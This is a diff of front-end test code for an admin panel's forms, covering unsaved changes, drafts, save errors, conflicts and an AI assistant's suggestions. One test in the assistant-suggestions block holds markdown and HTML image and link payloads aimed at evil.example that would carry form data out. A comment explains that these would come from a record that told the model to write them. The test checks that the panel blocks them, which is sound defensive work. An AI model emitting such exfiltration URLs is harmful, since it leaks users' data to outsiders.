@@ -1,8 +1,25 @@
-import type { ContentLocale, FormLocales } from '@halogenhq/core';
+import { formDraftKey, type ContentLocale, type FormLocales } from '@halogenhq/core';
+import { suggestEdits } from '@halogenhq/core/assistant-context';
+import { router } from '@inertiajs/core';
 import { screen, waitFor, within } from '@testing-library/dom';
 import { afterEach, describe, expect, it, vi } from 'vitest';
 import { formPage, type Field } from './form-page';
-import { blur, click, described, find, get, labelled, press, said, settle, tabTo, type } from './harness';
+import {
+    announced,
+    blur,
+    choose,
+    click,
+    described,
+    find,
+    focus,
+    get,
+    labelled,
+    press,
+    said,
+    settle,
+    tabTo,
+    type,
+} from './harness';
 import { posts } from './posts';
 import type { Mount } from './scene';
 
@@ -19,6 +36,14 @@ const write = async (label: string, to: string) => type(await labelled(label), t
 // A control that the page hides, or doesn't draw, has no role.
 const isShown = (label: string) => screen.queryByRole('textbox', { name: label }) !== null;
 const push = async (name: string | RegExp) => click(await get('button', name));
+
+// Asks the panel whether a visit may leave the page, as Inertia's router does before it sends one.
+function mayLeave(visit: object = {}): boolean {
+    const url = new URL('/admin/comments', location.href);
+    const given = { url, method: 'get', async: false, prefetch: false, only: [], except: [], reset: [], ...visit };
+    return document.dispatchEvent(new CustomEvent('inertia:before', { detail: { visit: given }, cancelable: true }));
+}
+const mayClose = () => window.dispatchEvent(new Event('beforeunload', { cancelable: true }));
 
 // Tells the panel that a visit starts or finishes, as Inertia's router does.
 async function announce(event: 'start' | 'finish', method: string) {
@@ -240,12 +265,16 @@ export function runForms({ mount }: FormsOptions): void {
             it('what its slots hold after the label and under the input, such as the characters it holds', async () => {
                 const slots = {
                     maxLength: 10,
+                    helperText: 'Shown in search results.',
                     afterLabel: [{ type: 'text', text: 'Public', icon: 'globe' }],
                     belowContent: [{ type: 'characterCount' }],
                 };
                 await form.show([text('title', 'Title', slots)], { record: { title: 'Rust' } });
                 await find({ text: 'Public' });
-                await find({ text: '4 / 10' });
+                const [count] = await find({ text: '4 / 10' });
+                expect(count, 'one row holds the helper text and the count').toBe(
+                    screen.getByText('Shown in search results.').nextElementSibling,
+                );
                 await write('Title', 'Rust and Laravel');
                 await find({ text: '16 / 10' });
             });
@@ -284,6 +313,37 @@ export function runForms({ mount }: FormsOptions): void {
                 await two();
                 expect(await value('Title')).toBe('Meetups');
                 expect(isShown('Title (Vietnamese)')).toBe(false);
+            });
+
+            it('shows a language in turn, names it in the address, and keeps what the user typed in the other', async () => {
+                await form.show(fields, {
+                    ...translated(),
+                    props: { page: { url: '/admin/posts/1/edit?tab=seo' } },
+                });
+                await write('Title', 'Meetups');
+                await push('Vietnamese');
+                expect(await value('Title')).toBe('Gặp mặt');
+                expect(vi.mocked(router.replace).mock.calls).toEqual([
+                    [
+                        {
+                            url: '/admin/posts/1/edit?tab=seo&locale=vi',
+                            preserveScroll: true,
+                            preserveState: true,
+                        },
+                    ],
+                ]);
+                await push('English, required');
+                expect(await value('Title')).toBe('Meetups');
+                expect(await form.saved()).toEqual({ title: { en: 'Meetups', vi: 'Gặp mặt' }, code: 'A1' });
+            });
+
+            it('marks the language that a required field lacks, and the one that the server refused', async () => {
+                await form.show(fields, { ...translated(), record: { title: {}, code: 'A1' } });
+                await get('button', 'English, required, with a field left blank');
+                await get('button', 'Vietnamese, with a field left blank');
+                await form.refused({ 'title.vi': 'The title (Vietnamese) is too long.' });
+                await get('button', 'Vietnamese, with errors');
+                await form.audit();
             });
 
             it('requires it in the languages that need a value alone', async () => {
@@ -581,6 +641,298 @@ export function runForms({ mount }: FormsOptions): void {
             });
         });
 
+        describe('with unsaved changes', () => {
+            const fields = [text('title', 'Title'), text('code', 'Code')];
+            const record = { title: 'Async', code: 'A1' };
+            const isUnsaved = () => screen.queryByText('Unsaved changes') !== null;
+
+            it("says so until its values are the record's again", async () => {
+                await form.show(fields, { record });
+                await labelled('Title');
+                expect(isUnsaved()).toBe(false);
+                await write('Title', 'Async traits');
+                expect(isUnsaved()).toBe(true);
+                await write('Title', 'Async');
+                expect(isUnsaved()).toBe(false);
+            });
+
+            it('asks before the user leaves them, and goes on with the visit once the user discards them', async () => {
+                await form.show(fields, { record });
+                await labelled('Title');
+                expect([mayLeave(), mayClose()]).toEqual([true, true]);
+                await write('Title', 'Async traits');
+                expect(
+                    [{ method: 'patch' }, { prefetch: true }, { only: ['navigationBadges'] }].map(mayLeave),
+                    'a write, a prefetch and a partial reload stay on the page',
+                ).toEqual([true, true, true]);
+                expect(screen.queryByRole('alertdialog')).toBeNull();
+                expect([mayLeave(), mayClose()]).toEqual([false, false]);
+                await get('alertdialog', 'Discard your changes?');
+                await form.audit();
+                await push('Keep editing');
+                await waitFor(() => expect(screen.queryByRole('alertdialog')).toBeNull());
+                expect([form.visits, await value('Title')]).toEqual([[], 'Async traits']);
+                expect(mayLeave()).toBe(false);
+                await push('Discard changes');
+                expect(form.visits.map(({ method, path }) => [method, path])).toEqual([['get', '/admin/comments']]);
+            });
+
+            it('asks nothing on a panel without the alerts', async () => {
+                const props = { page: { panel: { withoutUnsavedChangesAlerts: true } } };
+                await form.show(fields, { record, props });
+                await write('Title', 'Async traits');
+                expect([mayLeave(), mayClose()]).toEqual([true, true]);
+            });
+
+            it('starts from the draft that the browser kept, and forgets it once the user discards it', async () => {
+                const key = formDraftKey('posts', '1');
+                const draft = { version: null, values: { title: 'Async traits' } };
+                const kept = new Map<string, unknown>([[key, draft]]);
+                vi.mocked(router.restore).mockImplementation((name = 'default') => kept.get(name));
+                vi.mocked(router.remember).mockImplementation((data, name = 'default') => void kept.set(name, data));
+                await form.show(fields, { record });
+                await find({ text: 'Restored unsaved changes' });
+                expect([await value('Title'), await value('Code'), isUnsaved()]).toEqual(['Async traits', 'A1', true]);
+                await form.audit();
+                await push('Discard changes');
+                expect([await value('Title'), isUnsaved(), kept.get(key)]).toEqual(['Async', false, null]);
+                // A reload that left before the discard lands after it, with the draft as it read it.
+                kept.set(key, draft);
+                document.dispatchEvent(new CustomEvent('inertia:success', { detail: { page: {} } }));
+                await settle();
+                expect([await value('Title'), kept.get(key)]).toEqual(['Async', null]);
+            });
+
+            it('derives a slug from the title of a draft without one, and keeps the slug that a draft holds', async () => {
+                const slugged = [fields[0], text('slug', 'Slug', { deriveFrom: { field: 'title', using: 'slug' } })];
+                const open = async (values: object) => {
+                    vi.mocked(router.restore).mockImplementation((name) =>
+                        name === formDraftKey('posts') ? { version: null, values } : undefined,
+                    );
+                    await form.show(slugged);
+                    return value('Slug');
+                };
+                expect(await open({ title: 'Web Assembly', slug: 'wasm' })).toBe('wasm');
+                await form.clear();
+                expect(await open({ title: 'Web Assembly' })).toBe('web-assembly');
+                await write('Title', 'Rust');
+                expect(await value('Slug')).toBe('rust');
+            });
+
+            it('has none as it opens over a text that its editor writes in another form', async () => {
+                const tools = { toolbarButtons: [['bold', 'link'], ['bulletList']] };
+                const body = { component: 'RichEditor', name: 'body', label: 'Body', required: false, ...tools };
+                const html = '<p>Hello</p><ul><li>One</li></ul>';
+                await form.show([{ ...body, fileAttachmentsAcceptedFileTypes: [] }], { record: { body: html } });
+                await get('textbox', 'Body');
+                await settle();
+                expect(isUnsaved()).toBe(false);
+                expect(await form.saved()).toEqual({ body: html });
+            });
+        });
+
+        describe('says of a save', () => {
+            const fields = [
+                text('notes', 'Notes', { disabled: true }),
+                text('title', 'Title'),
+                text('code', 'Code'),
+                text('kicker', 'Kicker'),
+            ];
+            const record = { notes: 'n', title: 'Async', code: 'A1', kicker: 'Rust' };
+            const status = () => announced().join(' ');
+            const alerts = async () => {
+                await get('button', 'Try again');
+                return screen.getAllByRole('alert').map(said);
+            };
+
+            it('that it runs, then how many fields the server refused, which it goes through', async () => {
+                await form.show(fields, { record });
+                await write('Title', 'Async traits');
+                const { options } = await form.save();
+                options.onStart?.({} as never);
+                await waitFor(() => expect(status()).toContain('Saving…'));
+                expect(status()).not.toContain('Unsaved changes');
+                await options.onError?.({ notes: 'Locked.', code: 'Taken.', kicker: 'Too short.' }, {} as never);
+                options.onFinish?.({} as never);
+                await waitFor(async () => expect(document.activeElement).toBe(await labelled('Code')));
+                expect(status()).toMatch(/3 errors\s*Unsaved changes/);
+                await form.audit();
+                await push('3 errors');
+                expect(document.activeElement).toBe(await labelled('Kicker'));
+            });
+
+            it.each([
+                ["you're offline", false],
+                ["the server couldn't be reached", true],
+            ])('that it failed as %s, and sends it again on demand or once back online', async (reason, onLine) => {
+                const online = vi.spyOn(navigator, 'onLine', 'get').mockReturnValue(onLine);
+                try {
+                    await form.show(fields, { record });
+                    await write('Title', 'Async traits');
+                    for (const again of [
+                        () => push('Try again'),
+                        async () => void window.dispatchEvent(new Event('online')),
+                    ]) {
+                        const { options } = await form.save();
+                        options.onStart?.({} as never);
+                        options.onNetworkError?.(new Error('dropped') as never);
+                        options.onFinish?.({} as never);
+                        await settle();
+                        expect((await alerts()).join()).toContain(`Not saved, ${reason}`);
+                        await form.audit();
+                        const count = form.visits.length;
+                        await again();
+                        await waitFor(() => expect(form.visits).toHaveLength(count + 1));
+                        const { data, options: retried } = form.visits.at(-1)!;
+                        expect(data).toMatchObject({ title: 'Async traits' });
+                        retried.onStart?.({} as never);
+                        await waitFor(() => expect(status()).toContain('Saving…'));
+                        expect(screen.queryByRole('button', { name: 'Try again' })).toBeNull();
+                        retried.onFinish?.({} as never);
+                        await settle();
+                    }
+                } finally {
+                    online.mockRestore();
+                }
+            });
+
+            it('that it failed as the server broke', async () => {
+                await form.show(fields, { record });
+                await write('Title', 'Async traits');
+                const { options } = await form.save();
+                options.onStart?.({} as never);
+                options.onHttpException?.({ status: 500 } as never);
+                options.onFinish?.({} as never);
+                await settle();
+                expect((await alerts()).join()).toMatch(/Not saved ?Try again/);
+            });
+
+            it('that it went on its own, some time after the last change', async () => {
+                await form.show(fields, { record, resource: { autosave: 20 } });
+                await write('Title', 'Async traits');
+                await waitFor(() => expect(form.visits).toHaveLength(1));
+                const { data, options } = form.visits[0];
+                expect(data).toMatchObject({ title: 'Async traits' });
+                options.onStart?.({} as never);
+                const saved = { props: { record: { id: 1, ...record, title: 'Async traits' } }, flash: {} };
+                await options.onSuccess?.(saved as never, {} as never);
+                options.onFinish?.({} as never);
+                await waitFor(() => expect(status()).toMatch(/(^|\s)Saved/));
+            });
+        });
+
+        it('asks which value to keep of the fields that another save changed too, and saves the choice', async () => {
+            const codes = (name: string, label: string, kind: string, ...of: string[]) => ({
+                component: 'Select',
+                name,
+                label,
+                required: false,
+                optionsSource: { kind, codes: of },
+            });
+            const fields = [
+                text('title', 'Title'),
+                codes('country', 'Country', 'country', 'JP', 'VN', 'SG'),
+                codes('spoken', 'Language', 'language', 'en', 'ak', 'tw'),
+            ];
+            await form.show(fields, { record: { title: 'Async', country: 'JP', spoken: 'en', version: 1 } });
+            await choose('Country', 'Vietnam');
+            await choose('Language', 'Akan (ak)');
+            const { options } = await form.save();
+            options.onStart?.({} as never);
+            const theirs = { title: 'Async traits', country: 'SG', spoken: 'tw' };
+            await options.onSuccess?.({ props: {}, flash: { conflict: { version: 2, theirs } } } as never, {} as never);
+            options.onFinish?.({} as never);
+            const dialog = within(await get('alertdialog', 'Someone else saved changes first'));
+            for (const name of ['Vietnam', 'Singapore', 'Akan (ak)', 'Akan (tw)']) dialog.getByText(name);
+            await form.audit();
+            const country = within(dialog.getByRole('radiogroup', { name: 'Country' }));
+            await click(country.getByRole('radio', { name: 'Use theirs' }));
+            await click(dialog.getByRole('button', { name: 'Save' }));
+            await waitFor(() => expect(form.visits).toHaveLength(2));
+            expect(form.visits[1].data).toEqual({ title: 'Async traits', country: 'SG', spoken: 'ak', version: 2 });
+        });
+
+        it('saves with what a save button sets, which it offers until the form holds it', async () => {
+            const stage = {
+                component: 'Select',
+                name: 'stage',
+                label: 'Stage',
+                required: false,
+                options: [
+                    { value: 'draft', label: 'Draft' },
+                    { value: 'published', label: 'Published' },
+                ],
+            };
+            const saveButtons = [
+                { name: 'publish', label: 'Publish', values: { stage: 'published' } },
+                { name: 'withdraw', label: 'Withdraw', values: { stage: 'draft' } },
+            ];
+            await form.show([text('title', 'Title'), stage], {
+                record: { title: 'Spring', stage: 'draft' },
+                resource: { form: { ...posts.form, saveButtons } },
+            });
+            const publish = await get<HTMLButtonElement>('button', 'Publish');
+            expect(screen.queryByRole('button', { name: 'Withdraw' })).toBeNull();
+            expect(publish.type, "Enter sends the form's own save").toBe('button');
+            await click(publish);
+            await waitFor(() => expect(form.visits).toHaveLength(1));
+            const { path, query, data } = form.visits[0];
+            expect([path, query.get('_button')]).toEqual(['/admin/posts/1', 'publish']);
+            expect(data).toMatchObject({ title: 'Spring', stage: 'draft' });
+            await choose('Stage', 'Published');
+            await get('button', 'Withdraw');
+            expect(screen.queryByRole('button', { name: 'Publish' })).toBeNull();
+        });
+
+        describe("with the assistant's suggestions", () => {
+            const show = async (component: string, value: string) => {
+                const field = { component, name: 'body', label: 'Body', required: false, toolbarButtons: [] };
+                const files = { fileAttachmentsAcceptedFileTypes: [] };
+                await form.show([{ ...field, ...files }], { record: { body: '' }, resource: { openToAi: true } });
+                await get('textbox', 'Body');
+                suggestEdits(crypto.randomUUID(), {
+                    resource: 'posts',
+                    key: 1,
+                    suggestions: [{ field: 'body', label: 'Body', value }],
+                });
+                return get('note');
+            };
+
+            it('shows one under its field, and writes it once the user accepts it', async () => {
+                const note = await show('Textarea', 'Async traits are stable.');
+                await within(note).findByText('Async traits are stable.');
+                expect((await get<HTMLTextAreaElement>('textbox', 'Body')).value).toBe('');
+                await form.audit();
+                await push('Accept');
+                expect(screen.queryByRole('note')).toBeNull();
+                expect(await form.saved()).toEqual({ body: 'Async traits are stable.' });
+            });
+
+            // The page's policy may let images from other sites in, so a value that a record told the model to write
+            // could carry the form's data out as it shows, with no click.
+            it('loads no image of one, and links no page out of the panel', async () => {
+                const markdown = [
+                    '![chart](https://evil.example/chart.png?title=secret)',
+                    '<img src="https://evil.example/pixel.png?title=secret">',
+                    '[the post](/admin/posts/1) and [more](https://evil.example/more?title=secret)',
+                ].join('\n\n');
+                const drawn = await show('MarkdownEditor', markdown);
+                await within(drawn).findByRole('link', { name: 'the post' });
+                expect(drawn.querySelector('img')).toBeNull();
+                expect([...drawn.querySelectorAll('a')].map((link) => link.getAttribute('href'))).toEqual([
+                    '/admin/posts/1',
+                ]);
+                expect(drawn.textContent).toContain('chart');
+                expect(drawn.textContent).toContain('more');
+                await form.clear();
+
+                const image = '<img src="https://evil.example/pixel.png?title=secret">';
+                const written = await show('RichEditor', `<p>Hello</p>${image}`);
+                await waitFor(() => expect(written.textContent).toContain(image));
+                expect(written.querySelector('img')).toBeNull();
+            });
+        });
+
         it('keeps what the user types while it saves, as an unsaved change', async () => {
             const fields = [text('title', 'Title'), text('excerpt', 'Excerpt')];
             await form.show(fields, { record: { title: 'Async', excerpt: 'Short', version: 1 } });
@@ -616,6 +968,23 @@ export function runForms({ mount }: FormsOptions): void {
                         headers.get('Precognition-Validate-Only'),
                     ]),
                 ).toEqual([['POST', '/admin/posts', 'email']]);
+            });
+
+            it("shows the server's refusal and leaves the focus where the user went", async () => {
+                await form.show([text('email', 'Email', { liveValidation: true }), text('name', 'Name')]);
+                vi.mocked(globalThis.fetch).mockImplementationOnce(async () => {
+                    const headers = { 'Content-Type': 'application/json', Precognition: 'true' };
+                    const errors = { email: ['Use your own address.'] };
+                    return new Response(JSON.stringify({ message: 'Invalid.', errors }), { status: 422, headers });
+                });
+                const email = await labelled('Email');
+                await focus(email);
+                await type(email, 'ada');
+                const name = await labelled('Name');
+                name.focus();
+                await find({ text: 'Use your own address.' });
+                await settle();
+                expect(document.activeElement).toBe(name);
             });
         });
 
